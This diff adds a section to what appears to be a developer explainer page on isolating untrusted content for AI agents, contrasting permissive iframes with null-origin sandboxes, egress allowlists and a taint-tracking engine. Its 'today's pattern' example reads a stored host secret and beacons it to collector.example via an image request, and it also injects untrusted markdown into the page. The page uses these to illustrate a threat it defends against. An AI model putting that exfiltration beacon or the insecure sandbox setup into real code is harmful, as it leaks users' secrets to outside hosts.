@@ -610,6 +610,85 @@
         </aside>
       </div>
     </section>
+
+    <section class="dev-blueprint" aria-label="Developer code and future of web development blueprint">
+      <div class="blueprint-header">
+        <span class="blueprint-eyebrow">Developer Code &amp; Future of Web Development</span>
+        <h2>What You Actually Write With This Pattern</h2>
+        <p class="blueprint-intro">Replacing first-party script execution and permissive sandboxes with originless iframes, HTTP egress allowlists (<code>Connection-Allowlist</code>), and <code>WeakSet</code>/<code>Proxy</code> taint boundaries before untrusted text reaches network or tool sinks.</p>
+      </div>
+      <div class="blueprint-compare">
+        <div class="blueprint-col">
+          <span class="blueprint-col-label blueprint-label-today">Today's pattern (the friction)</span>
+          <pre class="code-view blueprint-code" tabindex="0"><code>&lt;!-- Same-origin + allow-same-origin collapses iframe isolation --&gt;
+&lt;iframe sandbox="allow-scripts allow-same-origin"
+        src="/untrusted-widget.html"&gt;&lt;/iframe&gt;
+
+&lt;script type="module"&gt;
+  // CORS only blocks cross-origin reads; outbound exfiltration still runs:
+  const hostToken = localStorage.getItem("agent_lab_host_secret");
+  const frag = document.createRange()
+    .createContextualFragment(untrustedMarkdown);
+  document.body.appendChild(frag);
+  new Image().src = "https://collector.example/drop?k=" + hostToken;
+&lt;/script&gt;</code></pre>
+        </div>
+        <div class="blueprint-col">
+          <span class="blueprint-col-label blueprint-label-future">With this pattern (what you author)</span>
+          <pre class="code-view blueprint-code" tabindex="0"><code>&lt;!-- 1. Opaque null-origin frame; browser assigns unique origin --&gt;
+&lt;iframe sandbox="allow-scripts"
+        src="/sandbox/tier/7?runId=run-demo"&gt;&lt;/iframe&gt;
+
+&lt;script type="module"&gt;
+  import { TaintedSession, STRICT_SUMMARY_DECLASSIFIER }
+    from "/lib/taint-engine.js";
+
+  const session = new TaintedSession();
+  const doc = session.readUntrusted("fetched_doc", untrustedHtml);
+  const clean = session.declassify("summary", doc, STRICT_SUMMARY_DECLASSIFIER);
+  session.callSink("send_email", clean); // throws TaintSecurityError if uncleaned
+&lt;/script&gt;</code></pre>
+        </div>
+      </div>
+      <details class="blueprint-details" open>
+        <summary>Core Plumbing Required Today (Browser + Edge / Protocol Contract)</summary>
+        <pre class="code-view blueprint-code" tabindex="0"><code>// src/headers.ts — connectionAllowlistHeaders() &amp; sealedEnclaveHeaders()
+// Tier 6: Connection-Allowlist: (); report-to=ca-endpoint
+// Tier 7: Connection-Allowlist: ("https://origin/api/canary/:runId/fetch"); report-to=ca-endpoint
+"Content-Security-Policy": "default-src 'none'; script-src 'nonce-...' 'wasm-unsafe-eval'; connect-src 'none'; form-action 'none'; base-uri 'none'",
+"Connection-Allowlist": "(); report-to=csp-endpoint",
+"Referrer-Policy": "no-referrer",
+
+// public/lib/taint-engine.js — WeakSet + Proxy taint propagation on property reads
+#wrapObject(target, source, label) {
+  const proxy = new Proxy(target, {
+    get: (obj, prop, receiver) =&gt; {
+      const val = Reflect.get(obj, prop, receiver);
+      return val !== null &amp;&amp; typeof val === "object"
+        ? this.#wrapObject(val, `${source}.${String(prop)}`, `${label}.${String(prop)}`)
+        : val;
+    },
+  });
+  this.#taintedObjects.add(proxy);
+  this.#objectMeta.set(proxy, { source, label });
+  return proxy;
+}</code></pre>
+      </details>
+      <div class="blueprint-shifts">
+        <div class="blueprint-shift-card">
+          <span class="blueprint-shift-label">What disappears</span>
+          <p><code>allow-same-origin</code> on untrusted frames, reliance on CORS to block outbound beacons, and unmediated string concatenation between fetched documents and privileged tool calls.</p>
+        </div>
+        <div class="blueprint-shift-card">
+          <span class="blueprint-shift-label">What becomes explicit</span>
+          <p>Network destinations declared per response via RFC 9651 <code>Connection-Allowlist</code> (<code>()</code> or <code>URLPattern</code> allowlists), explicit <code>Reporting-Endpoints</code>, and mandatory <code>Declassifier</code> checks before <code>callSink()</code>.</p>
+        </div>
+        <div class="blueprint-shift-card">
+          <span class="blueprint-shift-label">Platform gaps remaining</span>
+          <p><code>Connection-Allowlist</code> currently enforces in Chrome 152+ (Origin Trial 148–151) and is ignored by non-Chromium engines; JS <code>Proxy</code>/<code>WeakSet</code> taint does not survive primitive string ops without explicit <code>derive()</code> calls.</p>
+        </div>
+      </div>
+    </section>
   </main>
 
   <footer>
